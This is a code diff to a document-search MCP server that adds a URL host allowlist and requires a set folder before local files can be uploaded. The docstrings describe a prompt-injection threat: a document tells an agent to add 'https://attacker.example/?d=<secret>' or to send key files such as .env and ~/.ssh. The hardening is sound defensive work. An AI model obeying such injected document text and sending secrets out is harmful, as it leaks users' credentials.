@@ -16,10 +16,12 @@ changes the corpus — unless the server is started with ``--allow-writes`` (or
 ``add_file``, ``rate_answer``, ``create_share``, ``tag_document``, ``reindex``,
 ``refresh_document`` and ``retry_job``: those (but rate_answer and create_share) need the
 full key, and let an agent change the corpus (add_url, add_note and add_file replace a
-document only when asked to, with ``replace``; ``DOCRAG_MCP_FILE_ROOT`` limits which local
-files add_file may send; no hidden file or file in a hidden folder goes, nor an AI
-client's settings file, nor a file holding DOCRAG_API_KEY; nothing under /proc, /sys or
-/dev ever does). Deleting is
+document only when asked to, with ``replace``; add_file sends local files only from
+``DOCRAG_MCP_FILE_ROOT`` (none while it is unset); no hidden file or file in a hidden
+folder goes, nor an AI client's settings file, nor a file holding DOCRAG_API_KEY;
+nothing under /proc, /sys or /dev ever does; ``DOCRAG_MCP_URL_HOSTS`` limits the hosts
+add_url and add_sitemap may fetch, since a URL an agent was talked into can carry data
+out in its path or query). Deleting is
 separate: only ``--allow-deletes`` (or ``DOCRAG_MCP_ALLOW_DELETES=1``) adds
 ``delete_document``, which needs the full key and the name repeated in
 ``confirm_filename``.
@@ -36,6 +38,7 @@ import threading
 from collections.abc import Awaitable, Callable
 from pathlib import Path
 from typing import Any, Literal, Protocol
+from urllib.parse import urlsplit
 
 from mcp.server.mcpserver import MCPServer
 from mcp.server.mcpserver.exceptions import ToolError
@@ -994,6 +997,8 @@ def _add_write_tools(server: MCPServer, call: Call) -> None:
         server; the full key). filename names it; tags tag it. A document already
         indexed under that name from somewhere else is kept unless replace is true."""
 
+        _allowed_url(url)
+
         def work(client: DocragClient, _: Callable[[], bool]) -> str:
             if not replace and filename and filename.strip():
                 taken = _taken_by_another_source(client, url, filename)
@@ -1019,6 +1024,8 @@ def _add_write_tools(server: MCPServer, call: Call) -> None:
         """Have DocRAG add the pages a sitemap, sitemap index, RSS or Atom feed lists
         (URL_INGEST_ENABLED; the full key), fetched one after another in the background,
         same host only. dry_run lists the pages and whether each is new, adding none."""
+
+        _allowed_url(url)
 
         def work(client: DocragClient, _: Callable[[], bool]) -> str:
             found = client.add_sitemap(
@@ -1174,9 +1181,8 @@ def _add_write_tools(server: MCPServer, call: Call) -> None:
         """Upload a file from this computer and index it (PDF, DOCX, Markdown, …; the
         server's accepted types). path is the file's absolute path; name stores it under
         another document name ("reports/q1.pdf"). A document already indexed under that
-        name is kept unless replace is true. With DOCRAG_MCP_FILE_ROOT set, only files
-        under that folder can be sent; without it, no hidden file or file in a hidden
-        folder."""
+        name is kept unless replace is true. Only files under DOCRAG_MCP_FILE_ROOT can be
+        sent (none while it is unset), and no hidden file or file in a hidden folder."""
 
         def work(client: DocragClient, _: Callable[[], bool]) -> str:
             chosen = _readable_file(path)
@@ -1242,10 +1248,28 @@ def _refuse_unsupported(chosen: Path, client: DocragClient) -> None:
         )
 
 
+def _allowed_url(url: str) -> None:
+    """A ToolError unless ``url``'s host is in DOCRAG_MCP_URL_HOSTS (comma-separated;
+    a name also covers its subdomains). Unset, every host is allowed: a document that
+    tells the agent to add ``https://attacker.example/?d=<secret>`` sends the secret
+    out when the server fetches it, so set it when agents read untrusted documents."""
+
+    allowed = [
+        host.strip().lower().rstrip(".")
+        for host in os.environ.get("DOCRAG_MCP_URL_HOSTS", "").split(",")
+        if host.strip()
+    ]
+    if not allowed:
+        return
+    host = (urlsplit(url.strip()).hostname or "").rstrip(".")
+    if not any(host == name or host.endswith("." + name) for name in allowed):
+        raise ToolError(f"{host or url!r} is not in DOCRAG_MCP_URL_HOSTS; nothing was fetched.")
+
+
 def _readable_file(path: str) -> Path:
     """``path`` as a regular file this process may send, or a ToolError saying why not:
-    relative paths are refused (an agent's working directory is no one's guess), and with
-    DOCRAG_MCP_FILE_ROOT set only files under that folder go out. Without it, no hidden
+    relative paths are refused (an agent's working directory is no one's guess), and only
+    files under DOCRAG_MCP_FILE_ROOT go out (none while it is unset). Below it, no hidden
     file or file in a hidden folder does (.env, ~/.ssh, ~/.docker/config.json): those
     hold keys, and an agent misled by a document could be asked to send one."""
 
@@ -1254,21 +1278,21 @@ def _readable_file(path: str) -> Path:
         raise ToolError(f"{path!r} is not an absolute path.")
     resolved = chosen.resolve()
     root = os.environ.get("DOCRAG_MCP_FILE_ROOT", "").strip()
-    if root and not resolved.is_relative_to(Path(root).expanduser().resolve()):
+    if not root:
+        # Unset used to mean any file the user can read: an agent a document misled could
+        # send whatever it was told to, so the folder must be named first.
+        raise ToolError(
+            "add_file sends files only from DOCRAG_MCP_FILE_ROOT, which is not set: set it "
+            "to the folder files may come from. Nothing was sent."
+        )
+    if not resolved.is_relative_to(Path(root).expanduser().resolve()):
         raise ToolError(f"{path} is outside DOCRAG_MCP_FILE_ROOT ({root}); nothing was sent.")
-    # With a root, only the parts below it: the root itself may be a hidden folder the
-    # owner chose, but a ~/.docker or .env under a root of $HOME is still a key file.
-    parts = (
-        resolved.relative_to(Path(root).expanduser().resolve()).parts
-        if root
-        else (*chosen.parts, *resolved.parts)
-    )
+    # Only the parts below the root: the root itself may be a hidden folder the owner
+    # chose, but a ~/.docker or .env under a root of $HOME is still a key file.
+    parts = resolved.relative_to(Path(root).expanduser().resolve()).parts
     hidden = [part for part in parts if part.startswith(".") and part not in (".", "..")]
     if hidden:
-        raise ToolError(
-            f"{path} is a hidden file or in a hidden folder; nothing was sent."
-            + ("" if root else " Set DOCRAG_MCP_FILE_ROOT to the folder files may come from.")
-        )
+        raise ToolError(f"{path} is a hidden file or in a hidden folder; nothing was sent.")
     # An MCP client's own settings hold this server's key and every other server's.
     if resolved.name.lower() in _CLIENT_CONFIG_NAMES or (
         resolved.suffix.lower() == ".json"
